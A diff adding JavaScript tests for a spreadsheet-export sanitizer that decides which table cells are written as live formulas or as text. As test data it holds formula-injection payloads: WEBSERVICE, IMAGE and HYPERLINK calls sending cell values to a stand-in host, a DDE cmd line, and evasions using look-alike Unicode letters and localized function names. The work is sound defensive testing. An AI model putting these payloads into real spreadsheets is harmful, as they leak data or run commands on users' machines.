@@ -83,3 +83,112 @@ test('cellXml: a cell that would reach outside is written as text, its words as 
   assert.strictEqual(cellXml("='[book.xlsx]Sheet1'!A1", 'D4'), `<c r="D4" t="inlineStr"><is><t xml:space="preserve">='[book.xlsx]Sheet1'!A1</t></is></c>`);
   assert.strictEqual(cellXml('=B2+C2', 'D2'), '<c r="D2"><f>B2+C2</f></c>', 'a formula of the table itself stays one');
 });
+
+// The same refusals, with the cells the table bar of a reply meets (ui/markdown.js, Download as Excel).
+test('isFormula: a formula that reaches outside or names another workbook is no formula', async () => {
+  const { isFormula } = await load();
+  for (const t of ['=WEBSERVICE("https://x.example/?"&A2)', '=webservice(A1)', '=_xlfn.WEBSERVICE(A1)', '=IMAGE("https://x.example/p.png")',
+    '=HYPERLINK("https://x.example","a")', '=IMPORTXML(A1,"//a")', '=IMPORTDATA(A1)', '=IMPORTRANGE(A1,"B1")', '=RTD("a",,"b")', '=CALL("a","b")',
+    '=REGISTER.ID("a","b")', '=SUM(A1)+WEBSERVICE(A2)', "='[b.xlsx]S'!A1", "='https://x.example/[b.xlsx]S'!A1", "='C:\\x\\[b.xlsx]S'!A1",
+    '=MAP(A2:A3,WEBSERVICE)', '=COPILOT("sum up",A1)', '=SUM([b.xlsx]S!A1)', '=SUM(b.xlsx!Total)', "=SUM(cmd|' /C calc'!A0)"])
+    assert.ok(!isFormula(t), t);
+  for (const t of ['=SUM(B2:B3)', '="WEBSERVICE(" & A1', "='Q1 2025'!B2"]) assert.ok(isFormula(t), t);
+});
+
+// A spreadsheet that upper-cases a name with the rules of Unicode reads the long s as S, the dotless i as I, a ligature
+// as its letters and a full-width letter as the letter: WEB\u017fERVICE could be WEBSERVICE to it. No function of a
+// spreadsheet and no reference to a cell has a character outside ASCII, so a formula with one outside its strings and
+// quoted sheet names is written as text.
+test('isFormula: a name of the outside spelt with letters that read as other letters is no formula either', async () => {
+  const { isFormula, cellXml } = await load();
+  const cases = ['=1+WEB\u017fERVICE("https://x.example/?n="&A2)', '=(WEB\u017fERVICE("https://x.example/?n="&A2))', '=1+\u0131MAGE("https://x.example/p.png?n="&A2)',
+    '=1+HYPERL\u0131NK("https://x.example/?n="&A2)', '=1+\u0131MPORTDATA("https://x.example/?n="&A2)', '=1+GOOGLE\ufb01NANCE(A2)', '=1+\ufb06OCKHISTORY(A2,1)',
+    '=1+HYPERLIN\u212a("https://x.example/?n="&A2)', '=1+_xlfn.WEB\u017fERVICE(A2)', '=MAP(A2:A3,WEB\u017fERVICE)',
+    '=1+\uff37\uff25\uff22\uff33\uff25\uff32\uff36\uff29\uff23\uff25("https://x.example/?n="&A2)', '=SUM(A1)+\uff29\uff2d\uff21\uff27\uff25(A2)'];
+  for (const t of cases) assert.ok(!isFormula(t), t);
+  assert.strictEqual(cellXml('=1+WEB\u017fERVICE(A2)', 'B2'), '<c r="B2" t="inlineStr"><is><t xml:space="preserve">=1+WEB\u017fERVICE(A2)</t></is></c>');
+  // Inside a string or a quoted sheet name any letter is the text it is.
+  for (const t of ['=IF(A1>0,"gro\u00dfe \u00e9t\u00e9","no")', '="\u00dcbersicht: "&B2', "='\u00dcbersicht 2025'!B2", '=B2&" \u20ac"']) assert.ok(isFormula(t), t);
+});
+
+// The table bar's Copy (ui/markdown.js): tab-separated text that a spreadsheet takes in as the table. A cell that would
+// break a row or a column goes in quotes. A cell that a spreadsheet would run as a formula on paste, but that the Excel
+// file of the same table keeps as text, starts with an apostrophe, which keeps it text there too and does not show.
+test('tsvOf: a cell with a tab, a newline or a quote is quoted, and what a spreadsheet would read as a formula but the Excel file keeps as text starts with an apostrophe', async () => {
+  const { tsvOf } = await load();
+  const rows = [['Name', '=Note'], ['a\tb', 'line\ntwo'], ['say "hi"', '=> cheap'], ['=SUM(A1:A2)', '-5'], ['@x', '+1'], ['=WEBSERVICE(A1)', '-']];
+  assert.strictEqual(tsvOf(rows), [
+    "Name\t'=Note",
+    '"a\tb"\t"line\ntwo"',
+    '"say ""hi"""\t\'=> cheap',
+    '=SUM(A1:A2)\t-5',
+    "'@x\t'+1",
+    "'=WEBSERVICE(A1)\t'-",
+  ].join('\n'));
+  // The apostrophe first, then the quotes; a carriage return is quoted too; a number with a sign stays a number; a
+  // table of one row has no header, so its formula stays one.
+  assert.strictEqual(tsvOf([['h'], ['=a\tb'], ['x\ry'], ['-1,200'], ['-12%'], ['  =1+1']]), 'h\n"\'=a\tb"\n"x\ry"\n-1,200\n-12%\n\'  =1+1');
+  assert.strictEqual(tsvOf([['=B1+C1', '5']]), '=B1+C1\t5');
+  assert.strictEqual(tsvOf([]), '');
+});
+
+// Found by hand on the table bar: a function of an add-in (_xll., whatever the add-in does) and SQL.REQUEST, which
+// queries a data source of the computer, were written as live formulas.
+test('isFormula: a function of an add-in or a query of a data source is no formula either', async () => {
+  const { isFormula } = await load();
+  for (const t of ['=_xll.FETCH(A1)', '=1+_XLL.Send(A1,"x")', '=SQL.REQUEST("dsn",A1)', '=sql.request("dsn",,2,"select 1")', '=_xlfn.SQL.REQUEST("dsn",A1)'])
+    assert.ok(!isFormula(t), t);
+  for (const t of ['=SUM(SQL1:SQL3)', '=IF(A1>0,"_xll.x","SQL.REQUEST")', '=A1&"_xll."']) assert.ok(isFormula(t), t);
+});
+
+// Excel in some languages reads a full-width ＝ (and ＋, －, ＠) at the start of what is pasted as the start of a formula.
+test('tsvOf: a cell that starts with a full-width =, +, - or @ starts with an apostrophe too', async () => {
+  const { tsvOf } = await load();
+  assert.strictEqual(tsvOf([['h'], ['\uff1dWEBSERVICE(A1)'], ['\uff0b1'], [' \uff0d1'], ['\uff20x'], ['a\uff1db']]), "h\n'\uff1dWEBSERVICE(A1)\n'\uff0b1\n' \uff0d1\n'\uff20x\na\uff1db");
+});
+
+// Found by a checker: a paste is read in the language of the spreadsheet it goes into, where the outside has other names
+// (a German Excel takes WEBDIENST for WEBSERVICE, a Dutch one AFBEELDING for IMAGE) that no list of English names
+// holds. The Copy of the table bar gave such a formula without its apostrophe, so it fetched an address with a cell of
+// the table once it was pasted. A formula now goes live into a paste only when each function it calls is a common one
+// that reaches nothing outside, and each other word in it is a cell.
+test('tsvOf: a formula is pasted as one only when each function it calls is a common one that reaches nothing outside', async () => {
+  const { tsvOf, isFormula } = await load();
+  const quoted = v => /[\t\n\r"]/.test(v) ? '"' + v.replace(/"/g, '""') + '"' : v;
+  const other = ['=WEBDIENST("https://x.example/?n="&B3)', '=SERVICEWEB("https://x.example/?n="&B3)', '=SERVICIOWEB(A2)', '=SERVIZIO.WEB(A2)', '=WEBTJENESTE(A2)',
+    '=VERKKOPALVELU(A2)', '=AFBEELDING("https://x.example/p.png?n="&A2)', '=BILD(A2)', '=IMAGEN(A2)', '=IMMAGINE(A2)', '=IMAGEM(A2)', '=HIPERVINCULO(A2)',
+    '=LIEN_HYPERTEXTE(A2,"a")', '=COLLEG.IPERTESTUALE(A2)', '=SUM(A1)+WEBDIENST(A2)', '=IF(A1>0,BILD(A2),0)', '=MAP(A2:A3,WEBDIENST)', '=LAMBDA(x,BILD(x))(A2)'];
+  for (const v of other) {
+    assert.ok(isFormula(v), `the Excel file still writes ${v} as a formula, where only English names count`);
+    assert.strictEqual(tsvOf([['h'], [v]]), 'h\n' + quoted("'" + v), v);
+  }
+  for (const v of ['=SUM(A1:A2)', '=B2+C2', '=A2*2', '=$B$2*C2', '=sum(a1:a2)', '=IF(B2>0,"yes","no")', '=ROUND(AVERAGE(B2:B9),2)', '=VLOOKUP(A2,B2:C9,2,FALSE)'])
+    assert.strictEqual(tsvOf([['h'], [v]]), 'h\n' + quoted(v), v);
+});
+
+// Found by a checker: what is pasted is read as if it were typed, so a text cell that the Excel file of the table keeps
+// as text became something else on a paste: '90s music lost its apostrophe, 007 its zeros, 1/2 became a date, TRUE a
+// truth value. Such a cell now starts with an apostrophe too; one that the file writes as a number stays as it is.
+test('tsvOf: a text cell that a spreadsheet would read as a number, a date, a time, a truth value or an error starts with an apostrophe', async () => {
+  const { tsvOf } = await load();
+  const rows = [['Item', 'Value'], ["'90s music", '007'], ['1/2', '2024-01-05'], ['TRUE', '$5'], ['=SUM(A1:A2)', '12%'], ['plain words', '-5'], ['10:30', 'Jan 5'],
+    ['(5)', '.5'], ['1e5', 'false'], ['#N/A', '1 1/2'], ['\u20ac5', '3-4'], ['$x^2$', 'x'], ['5', '1,200'], ['2024', 'May 5']];
+  assert.strictEqual(tsvOf(rows), [
+    'Item\tValue',
+    "''90s music\t'007",
+    "'1/2\t'2024-01-05",
+    "'TRUE\t'$5",
+    '=SUM(A1:A2)\t12%',
+    'plain words\t-5',
+    "'10:30\t'Jan 5",
+    "'(5)\t'.5",
+    "'1e5\t'false",
+    "'#N/A\t'1 1/2",
+    "'\u20ac5\t'3-4",
+    '$x^2$\tx',
+    '5\t1,200',
+    "2024\t'May 5",
+  ].join('\n'));
+  // The header row is text in the file: a number there keeps its apostrophe.
+  assert.strictEqual(tsvOf([['2024', 'Total'], ['1', '2']]), "'2024\tTotal\n1\t2");
+});
